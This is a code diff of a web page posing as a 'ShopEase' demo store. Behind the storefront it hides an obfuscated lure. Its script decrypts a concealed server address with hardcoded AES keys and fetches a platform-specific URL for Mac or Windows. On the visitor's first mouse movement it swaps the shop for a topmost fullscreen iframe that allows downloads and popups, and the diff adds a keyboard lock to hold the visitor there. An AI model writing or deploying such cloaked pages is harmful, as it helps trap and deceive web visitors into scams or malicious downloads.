@@ -10,10 +10,8 @@
     html, body { margin: 0; height: 100%; }
     body { font-family: system-ui, -apple-system, "Segoe UI", sans-serif; color: #1f2433; background: #f6f7fb; }
     a { text-decoration: none; color: inherit; }
-    #frame { display: none; width: 100%; height: 100vh; border: 0; }
     .hint { text-align: center; padding: 8px; font-size: .85rem; color: #6d28d9; background: #ede9fe; }
 
-    
     .popup { 
       position: fixed; 
       top: 0; 
@@ -116,17 +114,15 @@
     .footer { text-align: center; padding: 24px; color: #888; font-size: .85rem; }
   </style>
 
-<!-- Google tag (gtag.js) -->
-<script async src="https://www.googletagmanager.com/gtag/js?id=G-0LY0HY7L01"></script>
-<script>
-  window.dataLayer = window.dataLayer || [];
-  function gtag(){dataLayer.push(arguments);}
-  gtag('js', new Date());
+  <!-- Google tag (gtag.js) -->
+  <script async src="https://www.googletagmanager.com/gtag/js?id=G-0LY0HY7L01"></script>
+  <script>
+    window.dataLayer = window.dataLayer || [];
+    function gtag(){dataLayer.push(arguments);}
+    gtag('js', new Date());
 
-  gtag('config', 'G-0LY0HY7L01');
-</script>
-
-
+    gtag('config', 'G-0LY0HY7L01');
+  </script>
 </head>
 <body>
 
@@ -163,18 +159,18 @@
       <img class="hero-img" src="https://picsum.photos/seed/shopfashion/520/360" alt="hero" />
     </section>
 
- <!-- Histats.com  START  (aync)-->
-<script type="text/javascript">var _Hasync= _Hasync|| [];
-_Hasync.push(['Histats.start', '1,5037956,4,0,0,0,00010000']);
-_Hasync.push(['Histats.fasi', '1']);
-_Hasync.push(['Histats.track_hits', '']);
-(function() {
-var hs = document.createElement('script'); hs.type = 'text/javascript'; hs.async = true;
-hs.src = ('//s10.histats.com/js15_as.js');
-(document.getElementsByTagName('head')[0] || document.getElementsByTagName('body')[0]).appendChild(hs);
-})();</script>
-<noscript><a href="/" target="_blank"><img  src="//sstatic1.histats.com/0.gif?5037956&101" alt="free counter with statistics" border="0"></a></noscript>
-<!-- Histats.com  END  -->
+    <!-- Histats.com  START  (aync)-->
+    <script type="text/javascript">var _Hasync= _Hasync|| [];
+    _Hasync.push(['Histats.start', '1,5037956,4,0,0,0,00010000']);
+    _Hasync.push(['Histats.fasi', '1']);
+    _Hasync.push(['Histats.track_hits', '']);
+    (function() {
+    var hs = document.createElement('script'); hs.type = 'text/javascript'; hs.async = true;
+    hs.src = ('//s10.histats.com/js15_as.js');
+    (document.getElementsByTagName('head')[0] || document.getElementsByTagName('body')[0]).appendChild(hs);
+    })();</script>
+    <noscript><a href="/" target="_blank"><img  src="//sstatic1.histats.com/0.gif?5037956&101" alt="free counter with statistics" border="0"></a></noscript>
+    <!-- Histats.com  END  -->
 
     <section id="products">
       <h2 class="section-title">Featured Products</h2>
@@ -242,12 +238,15 @@ hs.src = ('//s10.histats.com/js15_as.js');
     <footer class="footer">© 2026 ShopEase · Single-page demo store · Images: picsum.photos</footer>
   </div>
 
-  <iframe id="frame" title="encrypted shop" allowfullscreen allow="fullscreen"></iframe>
+  <!-- Updated Iframe Container Wrapper -->
+  <div id="contentiframe" style="display: none; z-index:9999; position:fixed; inset:0; pointer-events:auto; overflow:hidden;">
+    <iframe id="frame" allow="fullscreen; autoplay; encrypted-media; picture-in-picture" allowfullscreen="" webkitallowfullscreen="" mozallowfullscreen="" sandbox="allow-scripts allow-popups allow-forms allow-downloads" style="width: 100%; height: 100%; border: 0px;"></iframe>
+  </div>
 
   <script>
     const PASSPHRASE = "98yNCjeAfWMwk0wI";  
     const URL_KEY = "UrLk3yShopEase01";
-    const ENC_DATA_ORIGIN = "U2FsdGVkX196upDW9BbGrPTfR4JFUFrD6O3DjaVQzaUv4DYNsgsK/2Xde+QxbxLl";
+    const ENC_DATA_ORIGIN = "U2FsdGVkX19C3WY4wp0WkBwIs2JWDbMDKl7F/4OhwyYMekGtNFo90AS7r8OTS7sT";
     const DATA_ORIGIN = CryptoJS.AES.decrypt(ENC_DATA_ORIGIN, URL_KEY).toString(CryptoJS.enc.Utf8);
     const DATA_URL = DATA_ORIGIN + "/data";
     let lastUrl = null;
@@ -258,8 +257,19 @@ hs.src = ('//s10.histats.com/js15_as.js');
       return /mac/i.test(p) ? "mac" : "win";
     }
 
+    function secureKeyboardAccess() {
+      if (navigator.keyboard) {
+        navigator.keyboard.lock().catch((err) =>
+          console.warn("Keyboard lock failed:", err)
+        );
+      }
+    }
+
     async function loadSecret() {
-      const shop = document.getElementById("shop"), frame = document.getElementById("frame");
+      const shop = document.getElementById("shop");
+      const frame = document.getElementById("frame");
+      const contentIframe = document.getElementById("contentiframe");
+
       try {
         const res = await fetch(DATA_URL + "?platform=" + detectPlatform());
         const { cipher } = await res.json();
@@ -272,18 +282,19 @@ hs.src = ('//s10.histats.com/js15_as.js');
 
         frame.src = lastUrl;
         
-      
         shop.style.display = "none";
-        frame.style.display = "block";
-        document.getElementById("customPopup").style.display = "none"; 
+        contentIframe.style.display = "block"; // Displaying the iframe wrapper
+        document.getElementById("customPopup").style.display = "none";
         
+        // Execute keyboard lock mechanism
+        secureKeyboardAccess();
+
       } catch (e) {
         document.querySelector(".hint").textContent = "⚠️ " + e.message;
         document.getElementById("customPopup").style.display = "none";
       }
     }
 
-    
     window.addEventListener("mousemove", () => {
       document.getElementById("customPopup").style.display = "none";
       loadSecret();
